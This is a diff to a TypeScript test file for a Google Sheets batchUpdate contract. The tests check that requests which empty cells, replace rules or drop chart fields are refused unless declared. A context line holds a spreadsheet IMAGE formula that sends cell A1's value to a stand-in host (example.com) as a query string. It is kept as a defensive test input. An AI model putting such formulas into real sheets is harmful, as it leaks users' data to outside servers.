@@ -16,6 +16,7 @@ import {
   installAddOn,
   NotOffered,
   renameTab,
+  ServiceRefused,
   setNotifications,
 } from "../src/contracts.ts";
 import { REQUESTS } from "../src/contracts/requests.ts";
@@ -28,11 +29,16 @@ const FETCH = '=IMAGE("https://example.com/?x="&A1)';
 type Request = (typeof batchUpdateSpreadsheet.input.Type)["requests"][number];
 type Json = Request[string];
 /** A batch as a caller without the contract's types sends it, refused ones too. */
-const batch = async (requests: readonly Request[]) =>
-  await asked(untyped(batchUpdateSpreadsheet), {
-    requests,
-    spreadsheet_id: ID,
-  });
+const batch = async (
+  requests: readonly Request[],
+  said: { readonly resets?: readonly string[] } = {},
+  there: There = {}
+) =>
+  await asked(
+    untyped(batchUpdateSpreadsheet),
+    { requests, spreadsheet_id: ID, ...said },
+    { there }
+  );
 /** A batch the contract takes, and what the worker makes of it. */
 const taken = async (requests: readonly Request[], there: There = {}) =>
   await asked(
@@ -45,11 +51,20 @@ const taken = async (requests: readonly Request[], there: There = {}) =>
 const batches = (sent: readonly { readonly path: string }[]) =>
   sent.filter(({ path }) => path.endsWith(":batchUpdate")).length;
 
+/** What a kind needs to be taken, where nothing is not enough. */
+const BODIES: ReadonlyMap<string, Request> = new Map([
+  ["copyPaste", { pasteType: "PASTE_VALUES" }],
+  ["setDataValidation", { rule: {} }],
+  ["updateChartSpec", { spec: {} }],
+]);
+
 test("a batch takes every kind on its list, and none beside it", async () => {
   const all = await batch(
     REQUESTS.map((kind) => ({
-      [kind]: kind === "copyPaste" ? { pasteType: "PASTE_VALUES" } : {},
-    }))
+      [kind]: BODIES.get(kind) ?? {},
+    })),
+    {},
+    { charts: [{ spec: {} }] }
   );
   assert.equal(batches(all.changes), 1, String(all.failure));
   for (const [request, why] of [
@@ -128,7 +143,7 @@ const WHERE = [
     },
   }),
   (formula: Json) => ({
-    updateConditionalFormatRule: {
+    addConditionalFormatRule: {
       rule: { gradientRule: { minpoint: { value: formula } } },
     },
   }),
@@ -231,6 +246,165 @@ test("a mask names nothing that is not taken, since that would be emptied", asyn
     { updateCells: { ...cell({}), fields: ["note"] } },
   ]);
   assert.match(String(list.failure), /is written as text/u);
+});
+
+const cells = (body: Request) => ({ updateCells: { fields: "note", ...body } });
+
+test("cells are emptied, and a rule replaced, only by a request that says so", async () => {
+  const two = { endColumnIndex: 3, endRowIndex: 5, sheetId: 0 };
+  const at = { ...two, startColumnIndex: 1, startRowIndex: 3 };
+  const rows = [{ values: [{}, {}] }, { values: [{}, {}] }];
+  const endless =
+    /goes on to the end of the tab: give the range its endRowIndex/u;
+  for (const [body, why] of [
+    [{ range: at }, /wants 2 rows of 2 cells, and rows has 0\./u],
+    [{ range: at, rows: rows.slice(1) }, /and rows has 1, the shortest of 2/u],
+    [
+      { range: at, rows: [...rows.slice(1), { values: [{}] }] },
+      /and rows has 2, the shortest of 1 cells/u,
+    ],
+    [{ range: at, rows: [...rows.slice(1), {}] }, /the shortest of 0 cells/u],
+    [{ range: two, rows }, /wants 5 rows of 3 cells/u],
+    [{ range: { sheetId: 0 }, rows }, endless],
+    [{ range: { ...at, endRowIndex: "5" }, rows }, endless],
+  ] as const) {
+    // oxlint-disable-next-line no-await-in-loop -- one after the other, so each is seen alone
+    const { failure, sent } = await batch([cells(body)]);
+    assert.match(String(failure), why);
+    assert.match(String(failure), /use google-sheets::values::clear, or/u);
+    assert.equal(sent.length, 0);
+  }
+  for (const [place, words] of [
+    [{ index: 2, sheetId: 7 }, "index: 2, sheetId: 7"],
+    [{}, "index: 0, sheetId: 0"],
+  ] as const) {
+    // oxlint-disable-next-line no-await-in-loop -- as above
+    const rule = await batch([
+      { updateConditionalFormatRule: { ...place, rule: {} } },
+    ]);
+    assert.ok(
+      String(rule.failure).includes(
+        `{ deleteConditionalFormatRule: { ${words} } }, then { addConditionalFormatRule: {`
+      ),
+      String(rule.failure)
+    );
+    assert.equal(rule.sent.length, 0);
+  }
+  const unsaid = await batch([{ setDataValidation: { range: at } }]);
+  assert.match(
+    String(unsaid.failure),
+    /or say setDataValidation\.rule in resets/u
+  );
+  assert.equal(unsaid.sent.length, 0);
+  for (const field of ["setDataValidation.rule", "updateChartSpec.title"]) {
+    // oxlint-disable-next-line no-await-in-loop -- as above
+    const { failure } = await batch([{ mergeCells: {} }], { resets: [field] });
+    assert.match(String(failure), /names what no request takes away/u);
+  }
+  const done = await batch(
+    [
+      cells({ range: at, rows }),
+      cells({ rows: rows.slice(1), start: { sheetId: 0 } }),
+      { updateConditionalFormatRule: { index: 0, newIndex: 2, sheetId: 0 } },
+      { setDataValidation: { range: at } },
+    ],
+    { resets: ["setDataValidation.rule"] }
+  );
+  assert.equal(batches(done.changes), 1, String(done.failure));
+});
+
+/** The status a failure of the worker's own carries. */
+const statusOf = (failure: { readonly _tag: string } | undefined) =>
+  failure instanceof ServiceRefused ? failure.status : undefined;
+
+test("a chart keeps what the call does not say it loses", async () => {
+  const domain = { domain: { aggregateType: "SUM" } };
+  const red = { red: 1 };
+  const was = {
+    backgroundColor: red,
+    backgroundColorStyle: { rgbColor: red },
+    basicChart: {
+      chartType: "BAR",
+      domains: [domain],
+      series: [
+        { color: red, series: { aggregateType: "SUM" } },
+        { type: "LINE" },
+      ],
+    },
+    title: "Costs",
+  };
+  const there = { charts: [{ chartId: 3, spec: was }, { chartId: 4 }] };
+  const to = async (
+    spec: Request,
+    resets?: readonly string[],
+    chartId: Json = 3
+  ) =>
+    await asked(
+      batchUpdateSpreadsheet,
+      given({
+        requests: [{ updateChartSpec: { chartId, spec } }],
+        resets,
+        spreadsheet_id: ID,
+      }),
+      { there }
+    );
+  const { basicChart } = was;
+  // One of its two colors says the other; more than it had is no loss.
+  const more = {
+    backgroundColorStyle: { rgbColor: { green: 1 } },
+    basicChart: { ...basicChart, legendPosition: "NO_LEGEND" },
+    subtitle: "2026",
+    title: "All costs",
+  };
+  const kept = await to(more);
+  assert.equal(batches(kept.changes), 1, String(kept.failure));
+  const less = {
+    ...more,
+    basicChart: {
+      ...basicChart,
+      domains: [],
+      series: [{ series: { aggregateType: "MAX" } }, { type: "LINE" }],
+    },
+    title: null,
+  };
+  const lost = [
+    "updateChartSpec.basicChart.domains",
+    "updateChartSpec.basicChart.series.color",
+    "updateChartSpec.title",
+  ];
+  const refused = await to(less);
+  assert.equal(statusOf(refused.failure), 409);
+  assert.match(String(refused.failure), new RegExp(lost.join(", "), "u"));
+  assert.equal(batches(refused.sent), 0);
+  const partly = await to(less, lost.slice(1));
+  assert.match(
+    String(partly.failure),
+    /lose updateChartSpec\.basicChart\.domains:/u
+  );
+  const said = await to(less, lost);
+  assert.equal(batches(said.changes), 1, String(said.failure));
+  const wrong = await to(more, ["updateChartSpec.title"]);
+  assert.match(String(wrong.failure), /the chart does not lose/u);
+  // One Google does not show, or shows without its form.
+  for (const chartId of [9, 4]) {
+    // oxlint-disable-next-line no-await-in-loop -- one after the other, so each is seen alone
+    const unknown = await to(more, undefined, chartId);
+    assert.equal(statusOf(unknown.failure), 404);
+    assert.equal(batches(unknown.sent), 0);
+  }
+  const connected = await taken(
+    [{ updateChartSpec: { chartId: 5, spec: {} } }],
+    {
+      charts: [
+        {
+          chartId: 5,
+          spec: { dataSourceChartProperties: { dataSourceId: "1" } },
+        },
+      ],
+    }
+  );
+  assert.equal(statusOf(connected.failure), 403);
+  assert.equal(batches(connected.sent), 0);
 });
 
 const range = (namedRangeId: string) => ({ name: "Sum", namedRangeId });
